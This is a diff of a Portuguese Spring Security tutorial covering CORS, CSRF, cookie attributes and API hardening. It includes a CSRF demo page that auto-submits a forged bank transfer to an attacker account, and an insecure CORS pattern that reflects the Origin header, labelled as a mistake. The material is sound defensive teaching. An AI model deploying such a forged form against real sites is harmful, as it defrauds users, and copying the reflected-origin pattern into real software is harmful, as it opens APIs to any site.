+Quase todo desenvolvedor já perdeu uma tarde com CORS — em geral por acreditar que ele protege a API. Ele não protege.
 
-### Exercícios
+### A Same-Origin Policy
 
-1. Reproduza o BOLA: crie dois usuários, e mostre o usuário A lendo o pedido do B. Corrija com `findByIdAndClienteEmail`.
-2. Reescreva a regra com `@PreAuthorize` e um bean `@pedidoAuth`.
-3. Crie um DTO de cadastro que **não** aceita papéis e prove que `"papeis":["ADMIN"]` no JSON é ignorado.
-4. Escreva testes para 401, 403, 404 (dado de outro) e 200 (dono).
-
----
-
-## 9. CORS e CSRF
-
-São dois mecanismos **muito confundidos**, e os dois existem por causa de uma característica dos navegadores. Entender o **porquê** evita as duas piores reações: liberar tudo ou desligar tudo.
-
-### Fundamento: a Same-Origin Policy
-
-Uma **origem** é o trio **protocolo + domínio + porta**: `https://app.exemplo.com:443`. Por padrão, o navegador **impede** que uma página de uma origem **leia** respostas de outra origem. É a **Same-Origin Policy (SOP)**.
+:::definicao Origem
+O trio **protocolo + domínio + porta**. `https://app.exemplo.com:443` é uma origem. Por padrão, o navegador impede que uma página de uma origem **leia** respostas de outra.
+:::
 
 | Origem da página | Origem da API | Mesma origem? |
 | --- | --- | --- |
 | `https://app.com` | `https://app.com/api` | Sim |
-| `https://app.com` | `https://api.app.com` | **Não** (domínio diferente) |
+| `https://app.com` | `https://api.app.com` | **Não** (domínio) |
 | `https://app.com` | `http://app.com` | **Não** (protocolo) |
 | `http://localhost:3000` | `http://localhost:8080` | **Não** (porta) |
 
-### CORS (*Cross-Origin Resource Sharing*)
+### CORS é um relaxamento, não uma proteção
 
-O CORS é a forma **controlada** de o **servidor** dizer ao navegador: "esta outra origem **pode** ler minhas respostas". É um **relaxamento** da SOP, **não** um mecanismo de proteção da API.
-
-Pontos cruciais:
-
-- **CORS é aplicado pelo navegador.** `curl`, Postman e outros servidores **ignoram** CORS. Ele **não** protege a API de acessos diretos.
-- Um erro de CORS no console significa que o **navegador** bloqueou a **leitura** da resposta (a requisição, em geral, **chegou** ao servidor).
-
-**Requisições simples** (GET/POST simples) seguem direto. Já as que usam `Authorization`, `Content-Type: application/json`, `PUT`, `DELETE` etc. disparam antes um **preflight**, uma requisição `OPTIONS`:
-
-```text
-Navegador                                           API
-   │  OPTIONS /api/pedidos                           │
-   │  Origin: https://app.exemplo.com                │
-   │  Access-Control-Request-Method: POST            │
-   │  Access-Control-Request-Headers: authorization  │
-   │────────────────────────────────────────────────►│
-   │  200                                            │
-   │  Access-Control-Allow-Origin: https://app.exemplo.com
-   │  Access-Control-Allow-Methods: GET,POST,PUT,DELETE
-   │  Access-Control-Allow-Headers: authorization,content-type
-   │  Access-Control-Max-Age: 3600                   │
-   │◄────────────────────────────────────────────────│
-   │  POST /api/pedidos  (a requisição real)         │
-   │────────────────────────────────────────────────►│
+```bash title="terminal — a prova"
+curl -s http://localhost:8080/api/produtos        # funciona: curl ignora CORS por completo
 ```
 
-### Configurando CORS no Spring Security
+:::erro "Configurei CORS, então só o meu front acessa a API"
+Falso. CORS é aplicado **pelo navegador**, a partir de cabeçalhos que o servidor envia. Qualquer cliente que não seja navegador — `curl`, Postman, outro servidor, um script — ignora tudo. Quem protege a API é autenticação e autorização.
+:::
 
-Com o Spring Security, o CORS deve ser tratado **na cadeia de filtros** (para responder o preflight **antes** da autenticação):
+### O preflight
 
-```java
-@Bean
-SecurityFilterChain filterChain(HttpSecurity http) throws Exception {
-    http.cors(Customizer.withDefaults())          // usa o bean CorsConfigurationSource abaixo
-        .authorizeHttpRequests(a -> a.anyRequest().authenticated());
-    return http.build();
-}
+:::fluxo Requisição não simples
+Navegador | prepara a chamada
+OPTIONS | pergunta antes
+Servidor | responde o que permite
+Navegador | compara
+Requisição real | se permitido
+:::
 
-@Bean
-CorsConfigurationSource corsConfigurationSource(
-        @Value("${app.cors.origens}") List<String> origens) {
-    var cfg = new CorsConfiguration();
-    cfg.setAllowedOrigins(origens);                                   // lista EXATA
-    cfg.setAllowedMethods(List.of("GET", "POST", "PUT", "PATCH", "DELETE", "OPTIONS"));
-    cfg.setAllowedHeaders(List.of("Authorization", "Content-Type"));
-    cfg.setExposedHeaders(List.of("Location"));                       // cabeçalhos que o JS pode ler
-    cfg.setAllowCredentials(false);                                   // true só se usar cookies
-    cfg.setMaxAge(Duration.ofHours(1));
-
-    var source = new UrlBasedCorsConfigurationSource();
-    source.registerCorsConfiguration("/api/**", cfg);
-    return source;
-}
-```
-
-```yaml
-app:
-  cors:
-    origens: ${CORS_ORIGENS:http://localhost:3000}     # por ambiente (Fase 4: Profiles)
-```
-
-Regras importantes:
-
-- **Nunca** `allowedOrigins("*")` junto com `allowCredentials(true)`: o navegador (e o Spring) rejeitam, e liberar `*` para uma API autenticada é inseguro.
-- **Não reflita** o cabeçalho `Origin` recebido como se fosse permitido (equivale a `*`).
-- Use **lista explícita** por ambiente (dev, homologação, produção).
-- `@CrossOrigin` em controllers espalha regras difíceis de auditar; prefira **configuração central**.
-- Se há um **gateway** (Fase 10) tratando CORS, não duplique no serviço (cabeçalhos repetidos quebram).
-
-### CSRF (*Cross-Site Request Forgery*)
-
-O CSRF explora o fato de o navegador **enviar cookies automaticamente**. Cenário:
-
-```text
-1. Ana está logada em banco.com (cookie de sessão no navegador)
-2. Ana abre site-malicioso.com, que contém:
-     <form action="https://banco.com/transferir" method="POST">
-        <input name="para" value="conta-do-atacante"><input name="valor" value="5000">
-     </form>
-     <script>document.forms[0].submit()</script>
-3. O navegador envia o POST a banco.com COM o cookie da Ana
-4. banco.com acha que a requisição é legítima → transferência feita
-```
-
-O atacante **não lê** a resposta (a SOP impede), mas **causa o efeito**. A defesa é provar que a requisição **veio do seu próprio front-end**.
-
-### Defesas contra CSRF
-
-| Defesa | Como funciona |
-| --- | --- |
-| **Token CSRF** (padrão do Spring) | Servidor emite um token por sessão; o front envia em cabeçalho/campo; o atacante não consegue obtê-lo |
-| **Cookie `SameSite`** (`Lax` ou `Strict`) | O navegador **não envia** o cookie em requisições originadas de outro site |
-| Verificar `Origin`/`Referer` | Defesa complementar |
-| Exigir cabeçalho customizado | Navegadores só permitem cabeçalhos custom por CORS com preflight |
-
-### Quando é preciso proteger contra CSRF?
-
-| Cenário | CSRF? |
-| --- | --- |
-| Sessão por **cookie** (app web tradicional, SPA com cookie de sessão) | **Sim, mantenha ligado** |
-| API **stateless** com `Authorization: Bearer` (o token **não** vai automaticamente) | **Não é necessário**: o navegador não anexa o cabeçalho sozinho |
-| JWT guardado em **cookie** | **Sim**: voltou a ser enviado automaticamente |
-
-Por isso `csrf.disable()` é aceitável em API **puramente com Bearer**, e **perigoso** em qualquer coisa que use cookie. "Deu 403 no POST, então desabilitei o CSRF" **sem saber qual é o caso** é um erro grave.
-
-### CSRF com SPA e cookie (padrão do Spring)
-
-```java
-http.csrf(csrf -> csrf
-    .csrfTokenRepository(CookieCsrfTokenRepository.withHttpOnlyFalse())   // JS lê o cookie XSRF-TOKEN
-    .csrfTokenRequestHandler(new SpaCsrfTokenRequestHandler()));           // confira a doc: SPA/BREACH
-```
-
-O front lê o cookie `XSRF-TOKEN` e o devolve no cabeçalho `X-XSRF-TOKEN` em requisições que alteram estado (POST/PUT/PATCH/DELETE). O Angular faz isso automaticamente; em React/Vue você coloca num interceptor. A integração com SPAs tem detalhes de versão (proteção contra BREACH): **siga a documentação da sua versão**.
-
-### Atributos dos cookies
-
-```java
-ResponseCookie cookie = ResponseCookie.from("refresh", valor)
-    .httpOnly(true)          // JS não lê (mitiga XSS)
-    .secure(true)            // só via HTTPS
-    .sameSite("Strict")      // não enviado em requisições de outros sites
-    .path("/api/auth")       // só vai nas rotas necessárias
-    .maxAge(Duration.ofDays(7))
-    .build();
-response.addHeader(HttpHeaders.SET_COOKIE, cookie.toString());
-```
-
-| Atributo | Protege contra |
-| --- | --- |
-| `HttpOnly` | Roubo do cookie por JavaScript (XSS) |
-| `Secure` | Interceptação em HTTP |
-| `SameSite=Strict/Lax` | CSRF |
-| `Path`, `Domain` | Escopo do cookie |
-
-### Resumo: CORS × CSRF
-
-| | CORS | CSRF |
-| --- | --- | --- |
-| O que é | Permissão para **ler** respostas entre origens | Ataque que **faz o navegador enviar** requisição autenticada |
-| Quem aplica | **Navegador**, a partir de cabeçalhos do servidor | **Servidor**, validando um token/origem |
-| Protege a API? | **Não** (qualquer cliente fora do navegador ignora) | **Sim**, no cenário de cookies |
-| Erro típico | "blocked by CORS policy" no console | 403 em POST com cookie de sessão |
-
-### Mais exemplos na prática
-
-#### Reproduzindo o erro de CORS
-
-```html
-<!-- página servida em http://localhost:3000 -->
-<script>
-fetch('http://localhost:8080/api/produtos')
-  .then(r => r.json()).then(console.log)
-  .catch(console.error);
-</script>
-```
-
-```text
-Access to fetch at 'http://localhost:8080/api/produtos' from origin 'http://localhost:3000'
-has been blocked by CORS policy: No 'Access-Control-Allow-Origin' header is present
-on the requested resource.
-```
-
-Repare: a requisição **chegou** ao servidor. Quem bloqueou a leitura foi o navegador.
-
-```bash
-# prova de que CORS não protege a API
-curl -s http://localhost:8080/api/produtos        # funciona normalmente: curl ignora CORS
-```
-
-#### Configuração central, por ambiente
-
-```java
-@Configuration
-class CorsConfig {
-
-    @Bean
-    CorsConfigurationSource corsConfigurationSource(CorsProperties props) {
-        var cfg = new CorsConfiguration();
-        cfg.setAllowedOrigins(props.origens());                 // lista EXATA, por perfil
-        cfg.setAllowedMethods(List.of("GET","POST","PUT","PATCH","DELETE","OPTIONS"));
-        cfg.setAllowedHeaders(List.of("Authorization","Content-Type","X-Correlation-Id"));
-        cfg.setExposedHeaders(List.of("Location","X-Total-Count"));
-        cfg.setAllowCredentials(props.credenciais());           // true só se usar cookies
-        cfg.setMaxAge(Duration.ofHours(1));                     // cacheia o preflight
-
-        var source = new UrlBasedCorsConfigurationSource();
-        source.registerCorsConfiguration("/api/**", cfg);
-        return source;
-    }
-}
-```
-
-```java
-@Validated
-@ConfigurationProperties(prefix = "app.cors")
-record CorsProperties(@NotEmpty List<String> origens, boolean credenciais) {}
-```
-
-```yaml
-# application-dev.yml
-app.cors:
-  origens: [ "http://localhost:3000", "http://localhost:5173" ]
-  credenciais: false
----
-# application-prod.yml
-app.cors:
-  origens: [ "https://app.loja.com", "https://admin.loja.com" ]
-  credenciais: true
-```
-
-```java
-http.cors(Customizer.withDefaults());     // precisa estar NA cadeia, para o preflight passar antes do auth
-```
-
-#### Inspecionando o preflight
-
-```bash
+```bash title="terminal — simulando o preflight"
 curl -i -X OPTIONS http://localhost:8080/api/pedidos \
   -H "Origin: https://app.loja.com" \
   -H "Access-Control-Request-Method: POST" \
   -H "Access-Control-Request-Headers: authorization,content-type"
 ```
 
-```text
+```text title="resposta"
 HTTP/1.1 200
 Access-Control-Allow-Origin: https://app.loja.com
 Access-Control-Allow-Methods: GET,POST,PUT,PATCH,DELETE,OPTIONS
@@ -3333,81 +2766,214 @@ Access-Control-Max-Age: 3600
 Vary: Origin, Access-Control-Request-Method, Access-Control-Request-Headers
 ```
 
-```bash
-# origem não permitida
-curl -i -X OPTIONS http://localhost:8080/api/pedidos -H "Origin: https://site-malicioso.com" \
-  -H "Access-Control-Request-Method: POST"
-# HTTP/1.1 403  Invalid CORS request
+Requisições "simples" (GET e POST com tipos de conteúdo básicos) seguem direto. Qualquer coisa com `Authorization`, `Content-Type: application/json`, `PUT` ou `DELETE` dispara o preflight.
+
+### Configuração central
+
+```java title="src/main/java/br/com/loja/config/CorsConfig.java"
+@Configuration
+class CorsConfig {
+
+    @Bean
+    CorsConfigurationSource corsConfigurationSource(CorsProperties props) {
+        var cfg = new CorsConfiguration();
+        cfg.setAllowedOrigins(props.origens());                    // ① lista EXATA
+        cfg.setAllowedMethods(List.of("GET","POST","PUT","PATCH","DELETE","OPTIONS"));
+        cfg.setAllowedHeaders(List.of("Authorization","Content-Type","X-Correlation-Id"));
+        cfg.setExposedHeaders(List.of("Location","X-Total-Count"));  // ② o JS só lê o que for exposto
+        cfg.setAllowCredentials(props.credenciais());
+        cfg.setMaxAge(Duration.ofHours(1));                          // ③ cacheia o preflight
+
+        var source = new UrlBasedCorsConfigurationSource();
+        source.registerCorsConfiguration("/api/**", cfg);
+        return source;
+    }
+}
 ```
 
-#### O que **não** fazer em CORS
+```java title="src/main/java/br/com/loja/config/CorsProperties.java"
+@Validated
+@ConfigurationProperties(prefix = "app.cors")
+public record CorsProperties(@NotEmpty List<String> origens, boolean credenciais) {}
+```
 
-```java
+```yaml title="src/main/resources/application-dev.yml"
+app:
+  cors:
+    origens: [ "http://localhost:3000", "http://localhost:5173" ]
+    credenciais: false
+```
+
+```yaml title="src/main/resources/application-prod.yml"
+app:
+  cors:
+    origens: [ "https://app.loja.com", "https://admin.loja.com" ]
+    credenciais: true
+```
+
+```java title="src/main/java/br/com/loja/config/SecurityConfig.java"
+http.cors(Customizer.withDefaults());    // precisa estar NA cadeia, para o preflight passar antes do auth
+```
+
+### O que não fazer
+
+```java title="src/main/java/br/com/loja/exemplo/CorsErrado.java"
 cfg.setAllowedOrigins(List.of("*"));
-cfg.setAllowCredentials(true);                 // combinação proibida (e insegura)
+cfg.setAllowCredentials(true);                 // ❌ combinação proibida pelo próprio padrão
 
-cfg.setAllowedOriginPatterns(List.of("*"));    // equivalente a liberar tudo: evite em API autenticada
+cfg.setAllowedOriginPatterns(List.of("*"));    // ❌ equivale a liberar tudo em API autenticada
 
-// pior de todos: refletir a origem recebida
+// ❌ o pior: refletir a origem recebida
 String origem = request.getHeader("Origin");
 response.setHeader("Access-Control-Allow-Origin", origem);   // qualquer site passa a ter acesso
 ```
 
-#### Demonstrando o CSRF
+:::aviso CORS configurado em dois lugares
+Se um gateway já trata CORS e o serviço também, a resposta sai com cabeçalhos duplicados — e o navegador rejeita. Escolha **um** lugar.
+:::
 
-```html
-<!-- site-malicioso.com — a vítima só precisa abrir esta página -->
+### Diagnóstico rápido
+
+| Sintoma | Causa provável |
+| --- | --- |
+| "No 'Access-Control-Allow-Origin' header" | Origem não está na lista |
+| Erro só em POST/PUT, GET funciona | Preflight barrado: falta liberar método ou cabeçalho |
+| Funciona no Postman, falha no navegador | É CORS mesmo (Postman não aplica) |
+| Cookie não é enviado | Falta `allowCredentials` e `credentials: 'include'` no cliente |
+| Cabeçalho não aparece no JS | Falta `exposedHeaders` |
+
+:::mapa Mapa mental
+Same-Origin Policy é a regra; CORS é a exceção que o servidor concede.
+Aplicado pelo **navegador**: não protege a API de nenhum outro cliente.
+Preflight `OPTIONS` precisa passar antes da autenticação.
+Lista explícita de origens, por ambiente; nunca `*` com credenciais.
+Um único lugar na arquitetura configura CORS.
+:::
+
+```quiz
+P: CORS impede que um script acesse a sua API de fora do navegador?
++ Não: ele é aplicado pelo navegador, e qualquer outro cliente o ignora
+- Sim, bloqueia qualquer origem não listada
+- Sim, se `allowCredentials` for falso
+- Apenas para requisições POST
+> A proteção da API é autenticação e autorização; CORS trata de o que o navegador deixa a página **ler**.
+
+P: Por que `allowedOrigins("*")` com `allowCredentials(true)` é rejeitado?
++ Porque enviar credenciais para qualquer origem anularia a proteção da Same-Origin Policy
+- Porque o Spring não implementa essa combinação
+- Porque `*` só vale para GET
+- Porque exige HTTPS
+> O próprio padrão proíbe; o Spring e os navegadores apenas o cumprem.
+
+P: GET funciona e POST com JSON falha no navegador. O que investigar?
++ O preflight: provavelmente falta liberar o método ou o cabeçalho `Content-Type`
+- O certificado HTTPS
+- O token de autenticação
+- O tamanho do corpo
+> `Content-Type: application/json` basta para tornar a requisição "não simples".
+
+P: Por que `exposedHeaders` existe?
++ Porque, por padrão, o JavaScript só enxerga um conjunto mínimo de cabeçalhos da resposta
+- Para expor cabeçalhos ao servidor
+- Para listar cabeçalhos aceitos na requisição
+- Para evitar o preflight
+> Sem ele, o `Location` de um 201 é invisível para o cliente.
+```
+
+---
+
+## 14. CSRF e cookies
+
+CSRF é o ataque que explora o fato de o navegador enviar cookies automaticamente. Entender **quando** ele se aplica evita tanto deixar a porta aberta quanto desabilitar proteção por engano.
+
+### O ataque
+
+```html title="site-malicioso.com — a vítima só precisa abrir esta página"
 <h1>Você ganhou um prêmio!</h1>
 <form id="f" action="https://banco.com/transferir" method="POST">
-  <input type="hidden" name="para" value="conta-do-atacante">
+  <input type="hidden" name="para"  value="conta-do-atacante">
   <input type="hidden" name="valor" value="5000">
 </form>
 <script>document.getElementById('f').submit();</script>
 ```
 
-O navegador envia o cookie de sessão de `banco.com` **automaticamente**. Sem defesa, a transferência acontece.
+```text title="o que acontece"
+1. A vítima está logada em banco.com (cookie de sessão no navegador)
+2. Abre site-malicioso.com
+3. O navegador envia o POST para banco.com COM o cookie da vítima
+4. banco.com vê uma requisição autenticada e executa a transferência
+```
 
-#### Token CSRF em SPA
+O atacante **não lê** a resposta — a Same-Origin Policy impede. Mas o efeito já aconteceu.
 
-```java
+### Quando o CSRF se aplica
+
+| Cenário | Precisa de proteção? |
+| --- | --- |
+| Sessão por **cookie** (app web tradicional, SPA com cookie) | **Sim** |
+| API **stateless** com `Authorization: Bearer` | **Não**: o navegador não anexa o cabeçalho sozinho |
+| JWT guardado em **cookie** | **Sim**: voltou a ser enviado automaticamente |
+
+:::erro "Deu 403 no POST, então desabilitei o CSRF"
+Se a aplicação usa cookie de sessão, isso abriu a porta para o ataque acima. `csrf.disable()` só é aceitável em API puramente Bearer.
+:::
+
+### As defesas
+
+| Defesa | Como funciona |
+| --- | --- |
+| **Token CSRF** (padrão do Spring) | O servidor emite um token; o front o devolve em cabeçalho ou campo; o atacante não consegue lê-lo |
+| **Cookie `SameSite`** | O navegador não envia o cookie em requisições originadas de outro site |
+| Verificar `Origin`/`Referer` | Defesa complementar |
+| Exigir cabeçalho customizado | Navegador só o permite via CORS com preflight |
+
+### Token CSRF em SPA
+
+```java title="src/main/java/br/com/loja/config/SecurityConfig.java"
 @Bean
 SecurityFilterChain comCookie(HttpSecurity http) throws Exception {
     http.csrf(csrf -> csrf
         .csrfTokenRepository(CookieCsrfTokenRepository.withHttpOnlyFalse())   // JS lê XSRF-TOKEN
-        .ignoringRequestMatchers("/api/webhooks/**"));                        // webhook externo assinado
+        .ignoringRequestMatchers("/api/webhooks/**"));                        // webhook assinado
     return http.build();
 }
 ```
 
-```javascript
-// no front: lê o cookie e devolve no cabeçalho
+```javascript title="front/src/api.js"
 function csrfToken() {
-  return document.cookie.split('; ').find(c => c.startsWith('XSRF-TOKEN='))?.split('=')[1];
+  return document.cookie.split('; ')
+    .find(c => c.startsWith('XSRF-TOKEN='))
+    ?.split('=')[1];
 }
 
-fetch('/api/pedidos', {
+await fetch('/api/pedidos', {
   method: 'POST',
   credentials: 'include',
-  headers: { 'Content-Type': 'application/json', 'X-XSRF-TOKEN': decodeURIComponent(csrfToken()) },
+  headers: {
+    'Content-Type': 'application/json',
+    'X-XSRF-TOKEN': decodeURIComponent(csrfToken())
+  },
   body: JSON.stringify(pedido)
 });
 ```
 
-> A integração do CSRF com SPAs tem detalhes de versão (proteção contra BREACH, `CsrfTokenRequestAttributeHandler`, necessidade de um filtro que force a geração do token). Siga a documentação da sua versão do Spring Security.
+:::nota Detalhes mudam entre versões
+A integração do CSRF com SPAs tem particularidades por versão (proteção contra BREACH, `CsrfTokenRequestAttributeHandler`, necessidade de um filtro que force a geração do token). Siga a documentação da sua versão.
+:::
 
-#### Cookies bem configurados
+### Cookies bem configurados
 
-```java
+```java title="src/main/java/br/com/loja/auth/CookieFactory.java"
 ResponseCookie sessao = ResponseCookie.from("SESSION", valor)
-    .httpOnly(true)        // JavaScript não lê → mitiga roubo por XSS
-    .secure(true)          // só em HTTPS
-    .sameSite("Lax")       // "Strict" é mais seguro; "Lax" permite navegação vinda de links
+    .httpOnly(true)        // ① JavaScript não lê → mitiga roubo por XSS
+    .secure(true)          // ② só por HTTPS
+    .sameSite("Lax")       // ③ não enviado em POST vindo de outro site
     .path("/")
     .maxAge(Duration.ofHours(8))
     .build();
 ```
 
-```yaml
+```yaml title="src/main/resources/application.yml"
 server:
   servlet:
     session:
@@ -3423,11 +2989,20 @@ server:
 | `Lax` | Enviado em navegação de topo por GET; bloqueado em POST de outro site |
 | `None` | Sempre enviado — **exige** `Secure`; só com motivo claro |
 
-#### Decidindo em 30 segundos
+### CORS × CSRF, lado a lado
+
+| | CORS | CSRF |
+| --- | --- | --- |
+| O que é | Permissão para **ler** respostas entre origens | Ataque que **faz o navegador enviar** requisição autenticada |
+| Quem aplica | **Navegador**, a partir de cabeçalhos do servidor | **Servidor**, validando token ou origem |
+| Protege a API? | **Não** | **Sim**, no cenário de cookies |
+| Erro típico | "blocked by CORS policy" no console | 403 em POST com cookie de sessão |
+
+### Decidindo em 30 segundos
 
 ```text
 A API usa Authorization: Bearer e não usa cookies?
-   → CSRF pode ficar desabilitado. CORS precisa estar configurado para o front.
+   → CSRF pode ficar desabilitado. Configure CORS para o seu front.
 
 A aplicação usa cookie de sessão (ou JWT em cookie)?
    → CSRF LIGADO + SameSite + HttpOnly + Secure.
@@ -3436,196 +3011,106 @@ O front está em outro domínio e usa cookies?
    → CORS com allowCredentials=true, origem exata, e CSRF ligado.
 ```
 
----
+:::mapa Mapa mental
+CSRF explora o envio automático de **cookies**; sem cookie, não há CSRF.
+Token CSRF, `SameSite` e verificação de origem são defesas que se somam.
+`HttpOnly` protege contra XSS; `SameSite` contra CSRF; `Secure` contra interceptação.
+Desabilitar CSRF é uma decisão consciente, válida só em API Bearer.
+:::
 
-### Erros comuns
+```quiz
+P: Por que uma API que usa apenas `Authorization: Bearer` pode desabilitar o CSRF?
++ Porque o navegador não envia esse cabeçalho automaticamente em requisições de outros sites
+- Porque tokens JWT são imunes a CSRF
+- Porque a API é stateless
+- Porque o CORS já protege
+> O ataque CSRF depende de a credencial viajar sozinha — o que acontece com cookie, não com cabeçalho.
 
-- Achar que CORS protege a API de acesso externo.
-- `allowedOrigins("*")` + credenciais.
-- Esquecer de liberar o `OPTIONS` (preflight) antes da autenticação, ou configurar CORS **fora** do Security.
-- `csrf.disable()` com sessão/cookie.
-- CORS configurado em **dois lugares** (gateway e serviço), com cabeçalhos duplicados.
-- Cookie de autenticação **sem** `HttpOnly`, `Secure` ou `SameSite`.
+P: Guardar o JWT em cookie elimina qual risco e reintroduz qual?
++ Reduz o roubo por XSS (com `HttpOnly`) e reintroduz o risco de CSRF
+- Elimina CSRF e reintroduz XSS
+- Elimina os dois
+- Não muda nada
+> Por isso o cookie precisa de `SameSite` e, muitas vezes, de token CSRF junto.
 
-### Exercícios
+P: O que `SameSite=Lax` permite?
++ O cookie segue em navegação de topo por GET, mas não em POST vindo de outro site
+- O cookie nunca é enviado para outros sites
+- O cookie é enviado em qualquer situação
+- O cookie só vale para subdomínios
+> `Strict` é mais rígido e quebra o caso de clicar em um link externo e já chegar logado.
 
-1. Rode um front em `localhost:3000` chamando a API em `localhost:8080`, provoque o erro de CORS e resolva com `CorsConfigurationSource`.
-2. Com `curl -i -X OPTIONS` simule um preflight e leia os cabeçalhos `Access-Control-*`.
-3. Faça uma página HTML maliciosa com formulário contra sua API (com cookie de sessão) e prove o ataque CSRF; depois ative o token e veja o 403.
-4. Explique, para uma API Bearer e uma API com cookie, se `csrf.disable()` é seguro e por quê.
-
----
-
-## 10. Segurança de APIs
-
-Autenticação e papéis são o começo. Uma API real precisa também **limitar abusos, validar tudo, esconder detalhes internos e deixar rastros**. Este tópico reúne a "higiene" de uma API de produção.
-
-### HTTPS sempre
-
-Sem TLS, senhas e tokens trafegam em texto claro. Em produção, termine o TLS no **proxy/gateway/balanceador** ou na própria aplicação e **redirecione HTTP → HTTPS**:
-
-```java
-http.requiresChannel(c -> c.anyRequest().requiresSecure());    // atrás de proxy, configure forward headers
+P: Um POST com cookie de sessão retorna 403 e ninguém sabe por quê. Qual é a hipótese mais provável?
++ Falta o token CSRF na requisição
+- O usuário não tem permissão
+- O CORS está mal configurado
+- O cookie expirou
+> A resposta certa é fazer o front enviar o token, não desabilitar a proteção.
 ```
 
-```yaml
+---
+
+## 15. Endurecendo a API
+
+Autenticação e autorização resolvem quem entra. Esta aula trata do resto: limitar abusos, fechar cabeçalhos, proteger segredos e deixar rastro.
+
+### HTTPS e cabeçalhos
+
+```java title="src/main/java/br/com/loja/config/SecurityConfig.java"
+http.headers(h -> h
+    .contentSecurityPolicy(csp -> csp.policyDirectives(
+        "default-src 'none'; frame-ancestors 'none'; base-uri 'none'; form-action 'none'"))
+    .httpStrictTransportSecurity(hsts -> hsts.includeSubDomains(true).maxAgeInSeconds(31536000))
+    .referrerPolicy(r -> r.policy(ReferrerPolicyHeaderWriter.ReferrerPolicy.NO_REFERRER))
+    .frameOptions(FrameOptionsConfig::deny)
+    .permissionsPolicyHeader(p -> p.policy("geolocation=(), camera=(), microphone=()")));
+```
+
+```yaml title="src/main/resources/application.yml"
 server:
   forward-headers-strategy: framework      # respeita X-Forwarded-* do proxy
 ```
 
-Adicione o cabeçalho **HSTS** (o Spring Security envia por padrão em conexões seguras) para o navegador **só aceitar HTTPS** com o seu domínio.
-
-### Cabeçalhos de segurança
-
-O Spring Security já adiciona vários por padrão. Conheça-os e personalize:
+```bash title="terminal — conferindo"
+curl -sI https://api.loja.com/api/produtos | grep -iE 'strict|content-security|x-|referrer|permissions'
+```
 
 | Cabeçalho | Efeito |
 | --- | --- |
-| `Strict-Transport-Security` | Força HTTPS no navegador |
-| `X-Content-Type-Options: nosniff` | Impede o navegador de "adivinhar" o tipo do conteúdo |
-| `X-Frame-Options: DENY` | Impede *clickjacking* (página dentro de `<iframe>`) |
-| `Content-Security-Policy` | Restringe de onde scripts/estilos podem carregar (mitiga XSS) |
-| `Referrer-Policy` | Controla o que vai no `Referer` |
-| `Cache-Control: no-store` | Evita guardar respostas sensíveis em cache |
+| `Strict-Transport-Security` | O navegador passa a exigir HTTPS |
+| `X-Content-Type-Options: nosniff` | Impede adivinhação do tipo de conteúdo |
+| `X-Frame-Options: DENY` | Impede *clickjacking* |
+| `Content-Security-Policy` | Restringe de onde scripts podem carregar |
+| `Referrer-Policy` | Controla o que vaza no `Referer` |
 
-```java
-http.headers(h -> h
-    .contentSecurityPolicy(csp -> csp.policyDirectives("default-src 'none'; frame-ancestors 'none'"))
-    .referrerPolicy(r -> r.policy(ReferrerPolicyHeaderWriter.ReferrerPolicy.NO_REFERRER)));
-```
+:::dica Para API JSON, uma CSP restritiva é trivial
+`default-src 'none'` não quebra nada, porque a resposta não carrega script nem estilo. Se a mesma aplicação serve HTML, a política exige mais cuidado.
+:::
 
-Para uma API JSON pura, uma CSP restritiva (`default-src 'none'`) é segura e simples. Se a mesma aplicação serve HTML, a CSP exige mais cuidado.
+### Rate limit
 
-### Validação de entrada (de novo, agora como defesa)
-
-Toda entrada é **hostil até prova em contrário**: corpo, parâmetros, cabeçalhos, caminho, arquivos.
-
-- **Bean Validation** nas bordas (Fase 4): tipos, tamanhos, formatos.
-- **Allowlist** (permitir só o esperado) em vez de *denylist* (bloquear o que parece mau).
-- **Limites de tamanho**: corpo da requisição, upload, paginação (`size` máximo!).
-
-```yaml
-spring:
-  servlet.multipart:
-    max-file-size: 5MB
-    max-request-size: 10MB
-server:
-  tomcat.max-http-form-post-size: 1MB
-```
-
-```java
-@GetMapping("/api/produtos")
-Page<ProdutoDto> listar(@RequestParam(defaultValue = "0") @Min(0) int page,
-                        @RequestParam(defaultValue = "20") @Min(1) @Max(100) int size) { ... }
-```
-
-### Limite de taxa (*rate limiting*) e força bruta
-
-Sem limite, um atacante testa milhões de senhas ou derruba a API. Estratégias:
-
-| Onde | Como |
-| --- | --- |
-| **Gateway / proxy** (ideal) | Nginx, Kong, Spring Cloud Gateway com limitador (Fase 10) |
-| **Aplicação** | Bibliotecas como **Bucket4j** (token bucket), **Resilience4j RateLimiter** |
-| **Login** | Contador de falhas por conta **e** por IP, com bloqueio temporário e *backoff* |
-
-```java
-// Esboço com Bucket4j: 5 tentativas de login por minuto por IP
-private final Map<String, Bucket> baldes = new ConcurrentHashMap<>();   // em produção: Redis
-
-Bucket balde(String ip) {
-    return baldes.computeIfAbsent(ip, k -> Bucket.builder()
-        .addLimit(limit -> limit.capacity(5).refillIntervally(5, Duration.ofMinutes(1)))
-        .build());
-}
-
-@PostMapping("/api/auth/login")
-ResponseEntity<?> login(@RequestBody LoginRequest req, HttpServletRequest http) {
-    if (!balde(http.getRemoteAddr()).tryConsume(1)) {
-        return ResponseEntity.status(HttpStatus.TOO_MANY_REQUESTS)
-            .header("Retry-After", "60").build();             // 429
-    }
-    ...
-}
-```
-
-Cuidados: guarde os contadores em **Redis** (Fase 5) se há várias instâncias; **não** confie cegamente em `X-Forwarded-For` (pode ser forjado); bloqueio de conta pode virar **negação de serviço** (o atacante tranca a conta da vítima), então prefira atraso progressivo e CAPTCHA a bloqueio permanente.
-
-### Erros que não vazam informação
-
-```java
-// RUIM: stack trace e SQL para o cliente
-"org.postgresql.util.PSQLException: ERROR: duplicate key value violates unique constraint \"uk_usuario_email\""
-
-// BOM: mensagem neutra para o cliente; detalhe só no log, com um id de correlação
-ProblemDetail pd = ProblemDetail.forStatusAndDetail(HttpStatus.CONFLICT, "Não foi possível concluir o cadastro");
-```
-
-```yaml
-server:
-  error:
-    include-message: never
-    include-stacktrace: never
-    include-binding-errors: never
-```
-
-Lembre do exemplo do cadastro: "e-mail já existe" **revela** quem tem conta. Uma alternativa é **sempre responder igual** ("se o e-mail for válido, enviaremos instruções") e tratar o resto por e-mail.
-
-### Segredos e configuração
-
-- **Nada** de segredos no repositório, no `application.yml` ou em imagens Docker.
-- Use **variáveis de ambiente**, **Docker/Kubernetes secrets** ou um cofre (**Vault**, AWS/GCP/Azure Secrets Manager).
